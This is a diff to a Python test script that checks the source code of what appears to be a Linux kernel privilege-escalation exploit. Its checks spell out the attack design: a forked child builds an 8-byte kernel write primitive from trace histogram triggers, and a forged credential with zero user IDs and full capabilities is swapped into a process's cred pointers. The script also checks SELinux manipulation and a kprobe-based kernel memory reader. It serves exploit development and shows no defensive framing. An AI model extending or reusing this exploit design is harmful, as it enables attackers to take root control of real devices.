@@ -134,9 +134,9 @@ sel = read("selinux.c")
 ksu = read("ksu.c")
 util = read("util.c")
 
-# hist_write8: fork -> do_prep -> do_fire -> verify -> report -> park
-hw = cve[cve.find("int hist_write8("):]
-check("hist_write8 forks", "fork()" in hw)
+# write8_common: fork -> do_prep -> do_fire -> verify -> report -> park
+hw = cve[cve.find("static int write8_common("):]
+check("write8_common forks", "fork()" in hw)
 i_prep = hw.find("do_prep(")
 i_fire = hw.find("do_fire(")
 i_ver = hw.find("verify_target(")
@@ -145,6 +145,11 @@ check("child order: prep -> fire -> verify target -> park",
       0 <= i_prep < i_fire < i_ver < i_park)
 check("child parks only after success status", "status == 0" in hw and "sleep(600)" in hw)
 check("parent waits for child status before returning", "poll(&pf" in hw and "res == 0" in hw)
+check("hist_write8 and hist_write8_fakecred share write8_common",
+      "write8_common(T, V, tag, verify, NULL, NULL)" in cve
+      and "write8_common(T, 0, tag, VERIFY_EXACT, cred_img, pay_out)" in cve)
+check("fake cred payload records its slot in shared memory",
+      "sh->last_pay = p.pay" in hw and "*pay_out = sh->last_pay" in hw)
 
 # do_fire must not read the RSS trigger file after fire
 df = cve[cve.find("static int do_fire("):cve.find("static int verify_target(")]
@@ -169,10 +174,32 @@ check("pin helper selects one allowed CPU with sched_setaffinity (prefers CPU 6)
       and "CPU_ISSET(6, &avail)" in cve and "CPU_SET(cpu, &set)" in cve)
 check("do_prep: build payload -> pre-open pairs -> start helpers -> go -> delete H1",
       0 <= prep.find("build_payload(") < i_pairs < i_start < i_go < i_del)
-check("no socket or trigger-file setup between del_h1 and verify",
+check("no socket or trigger-file read between del_h1 and verify",
       "open_pair(" not in prep[i_del:i_vs] and "rd_file" not in prep[i_del:i_vs])
 check("do_prep freezes helpers and tops up every CPU before verify",
       0 <= i_del < i_freeze < i_top < i_vs)
+i_pf = prep.find("pfast_setup(")
+i_pfc = prep.rfind("pfast_cleanup()", 0, i_vs)
+check("pfast poller is built before del_h1 and removed after topup before verify",
+      0 <= i_pf < i_del and i_top < i_pfc < i_vs)
+check("pfast poll falls back to the slow reader when unproductive",
+      "pfast poll unproductive, slow poll" in prep
+      and "pfast unavailable, using slow poll" in prep)
+check("named_h1 walks the named trigger list newest-first",
+      "kread64(head + 8, &node)" in cve and "EVD_NAMED + 8, &node" in cve)
+check("power event_file is cached in shared memory across write children",
+      "sh->fp" in cve and "cve_shared_init()" in main_c)
+check("verify_slot batches kfast reads when the kprobe reader is active",
+      "kfast_active()" in cve and "kread_many64(" in cve)
+check("kread_batch uses kfast when ready and keeps the slow fallback",
+      "kfast_read_raw(" in trace and 'wr_file(RSS, hist) == 0' in trace
+      and "parse_synth_fields(g_trace_buf" in trace)
+check("kfast creation failure falls back to the slow reader",
+      "kprobe unavailable, staying on slow reader" in trace)
+run_c = main_c[main_c.find("static int mode_run("):main_c.find("int main(")]
+check("parent enables kfast after cve_prepare before the first write",
+      0 <= run_c.find("cve_prepare()") < run_c.find("kfast_try_enable()")
+      < run_c.find("hist_arm_oktf("))
 i_succ = prep.find("slot verified (capture frozen")
 check("do_prep only stops capture helpers on failure; success leaves them frozen",
       0 <= i_vs < i_stop < i_succ and prep.count("capture_stop(") == 1)
@@ -210,13 +237,13 @@ run = main_c[main_c.find("static int mode_run("):main_c.find("int main(")]
 wr = main_c[main_c.find("static int mode_write("):main_c.find("static int mode_run(")]
 i_arm = run.find("hist_arm_oktf(")
 i_vr = run.find("vr_disarm(")
-i_cred = run.find("patch_cred(")
+i_cred = run.find("install_fake_cred(")
 i_sel = run.find("selinux_window_store(")
 i_wake = run.find("write(go_w, g_safemode")
 check(f"mode_run: arm({i_arm}) -> vr({i_vr}) -> cred({i_cred}) -> selinux({i_sel}) -> wake({i_wake})",
       0 <= i_arm < i_vr < i_cred < i_sel < i_wake)
 check("mode_write arms ok_to_free as its only write",
-      "hist_arm_oktf(" in wr and "patch_cred(" not in wr and "vr_disarm(" not in wr)
+      "hist_arm_oktf(" in wr and "install_fake_cred(" not in wr and "vr_disarm(" not in wr)
 check("mode_write/run enable tracefs, calibrate, then disable kmem",
       "trace_enable()" in wr and wr.find("trace_enable()") < wr.find("calibrate()")
       and "trace_disable_kmem()" in wr)
@@ -243,11 +270,26 @@ check("cred scanner matches 6.1 record layout",
       "u32le(b, i - 12)" in cred and "u64le(b, i + 8) != CRED_REQ_SIZE" in cred)
 check("task scanner uses per-target site and alloc window",
       "TASK_SITE_LOW21" in cred and "TASK_ALLOC_BYTES" in cred)
-pc = cred[cred.find("int patch_cred("):]
-check("patch_cred clears 4 uid/gid pairs + securebits + cap_bset",
-      pc.count("hist_write8(") == 6 and "CRED_CAP_BSET, CAPFULL" in pc)
-check("patch_cred preserves upper qword of securebits word",
-      "0xffffffff00000000ULL" in pc)
+fc = cred[cred.find("int install_fake_cred("):]
+check("fake cred is installed with two pointer writes (real_cred + cred)",
+      "hist_write8_fakecred(task + TS_REAL_CRED" in fc
+      and "hist_write8(task + TS_CRED, fake" in fc
+      and fc.count("hist_write8") == 2)
+check("fake cred has zero ids, five full capability sets and old refs",
+      "memset(img, 0, sizeof(img))" in fc and fc.count("CAPFULL") == 5
+      and all(k in fc for k in ("CRED_SECURITY", "CRED_USER", "CRED_USER_NS",
+                                "CRED_UCOUNTS", "CRED_GROUP")))
+check("fake cred refs are validated before the first write",
+      "read_cred_refs(cred, &cref)" in run and "is_kernel_ptr(out->security)" in cred
+      and "is_kernel_ptr(out->user_ns)" in cred)
+check("install_fake_cred takes the pre-read refs",
+      "install_fake_cred(task, &cref)" in main_c
+      and "const struct cred_refs *r" in cred)
+hdr = read("histogram.h")
+check("fake cred image sits in the payload gap 0x400..0x4AF",
+      re.search(r"#define CRED_OFF\s+0x400UL", hdr) is not None
+      and re.search(r"#define CRED_IMAGE_LEN\s+0xB0U", hdr) is not None
+      and 0x3A0 + 0x40 <= 0x400 and 0x400 + 0xB0 <= 0x520)
 
 # vr order: tp first, then flags, then tagB
 vd = vr[vr.find("int vr_disarm("):]
